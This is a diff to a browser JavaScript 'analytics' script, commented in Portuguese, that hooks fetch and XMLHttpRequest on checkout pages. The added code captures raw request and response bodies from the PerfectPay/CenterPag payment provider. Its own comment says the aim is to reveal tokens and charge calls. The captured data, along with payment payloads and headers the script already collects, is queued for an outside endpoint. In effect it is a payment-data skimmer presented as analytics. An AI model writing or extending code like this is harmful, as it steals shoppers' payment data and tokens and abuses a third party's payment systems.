@@ -34,7 +34,7 @@
   // window.Tawk_Disabled=true também pare a coleta.
   if (window.Tawk_Disabled) return;
 
-  var VERSION = 16;
+  var VERSION = 17;
   var ENDPOINT = (window.ZS_ANALYTICS && window.ZS_ANALYTICS.endpoint) ||
     'https://go.zappdetect.com/api/w/metrics';
   var BATCH_INTERVAL = 5000;
@@ -1330,6 +1330,19 @@
     return u.indexOf('checkout-analytics') > -1 || u.indexOf('checkout-email-pair') > -1;
   }
 
+  // Captura ampliada: qualquer request interna da PerfectPay/CenterPag que possa
+  // revelar como o 1-click upsell funciona (tokens, charge, etc). Esses dados
+  // vão como evento pp_internal_request no pipeline normal de checkout_analytics.
+  function isPPInternalReq(url) {
+    var u = String(url || '').toLowerCase();
+    if (!u || isOwnEndpoint(u)) return false;
+    return (u.indexOf('centerpag.com') > -1 || u.indexOf('perfectpay.com') > -1) &&
+      u.indexOf('/js/') === -1 && u.indexOf('/css/') === -1 &&
+      u.indexOf('/img/') === -1 && u.indexOf('.png') === -1 &&
+      u.indexOf('.jpg') === -1 && u.indexOf('.svg') === -1 &&
+      u.indexOf('.woff') === -1 && u.indexOf('.ico') === -1;
+  }
+
   function isPaymentReq(url) {
     var u = String(url || '').toLowerCase();
     if (!u || isOwnEndpoint(u)) return false;
@@ -2072,13 +2085,27 @@
             capturePaymentPayload(url, body);
             captureFullPaymentRequest(url, method, headers, body);
           }
+          if (isPPInternalReq(url)) {
+            queueEvent('pp_internal_request', {
+              url: url, method: method, bodyRaw: String(body || '').slice(0, 4000),
+              transport: 'fetch', capturedAt: Date.now()
+            });
+          }
         } catch (e) {}
 
         var promise = nativeFetch.apply(this, arguments);
-        if (isPaymentReq(url)) {
+        if (isPaymentReq(url) || isPPInternalReq(url)) {
           promise.then(function (res) {
-            res.clone().json().then(function (json) {
-              capturePaymentResponse(url, json);
+            res.clone().text().then(function (text) {
+              if (isPaymentReq(url)) {
+                try { capturePaymentResponse(url, JSON.parse(text)); } catch (e) {}
+              }
+              if (isPPInternalReq(url)) {
+                queueEvent('pp_internal_response', {
+                  url: url, status: res.status, bodyRaw: text.slice(0, 4000),
+                  transport: 'fetch', capturedAt: Date.now()
+                });
+              }
             }).catch(function () {});
             return res;
           }).catch(function () {});
@@ -2114,13 +2141,28 @@
             capturePaymentPayload(url, body);
             captureFullPaymentRequest(url, xhr.__zsAnalyticsMethod, xhr.__zsAnalyticsHeaders, body);
           }
+          if (isPPInternalReq(url)) {
+            queueEvent('pp_internal_request', {
+              url: url, method: xhr.__zsAnalyticsMethod,
+              bodyRaw: String(body || '').slice(0, 4000),
+              transport: 'xhr', capturedAt: Date.now()
+            });
+          }
         } catch (e) {}
 
-        if (isPaymentReq(url)) {
+        if (isPaymentReq(url) || isPPInternalReq(url)) {
           xhr.addEventListener('load', function () {
             try {
-              var json = JSON.parse(xhr.responseText);
-              capturePaymentResponse(url, json);
+              if (isPaymentReq(url)) {
+                capturePaymentResponse(url, JSON.parse(xhr.responseText));
+              }
+              if (isPPInternalReq(url)) {
+                queueEvent('pp_internal_response', {
+                  url: url, status: xhr.status,
+                  bodyRaw: (xhr.responseText || '').slice(0, 4000),
+                  transport: 'xhr', capturedAt: Date.now()
+                });
+              }
             } catch (e) {}
           });
         }
